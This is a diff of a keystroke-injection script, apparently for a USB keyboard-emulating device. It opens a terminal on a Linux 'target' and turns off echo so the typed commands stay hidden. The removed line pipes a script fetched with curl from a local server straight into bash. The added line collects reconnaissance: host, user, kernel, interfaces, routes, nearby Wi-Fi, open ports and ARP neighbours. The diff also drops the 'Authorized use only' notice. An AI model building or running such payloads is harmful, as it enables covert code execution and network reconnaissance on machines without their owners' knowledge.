@@ -1,11 +1,11 @@
 REM DarkSecLabz network inventory (Linux)
-REM Read-only local network report. No passwords, PSKs or keychain access.
-REM Authorized use only.
+REM Offline: runs directly in the target terminal. No curl or server.
+REM Read-only. No passwords, PSKs or keychain access.
 DELAY 1000
 CTRL ALT t
 DELAY 1500
-STRING clear; stty -echo
+STRING clear; printf '[*] collecting network inventory...\n'; stty -echo
 ENTER
 DELAY 300
-STRING command -v curl>/dev/null&&curl -4 --noproxy '*' -fsSL --retry 2 --http1.1 http://cinder.local:8081/network-inventory.sh|bash;stty echo</dev/tty
+STRING echo DARKSECLABZ NETWORK; echo HOST $(hostname); echo USER $(whoami); echo KERNEL $(uname -srm); echo; echo INTERFACES; ip -br a; echo; echo ROUTES; ip route; echo; echo WIFI; nmcli dev wifi list --rescan no 2>/dev/null | head -25; echo; echo PORTS; ss -tuln | head -30; echo; echo NEIGH; ip neigh | head -25; echo; echo STORAGE; df -h | head -12; stty echo </dev/tty
 ENTER
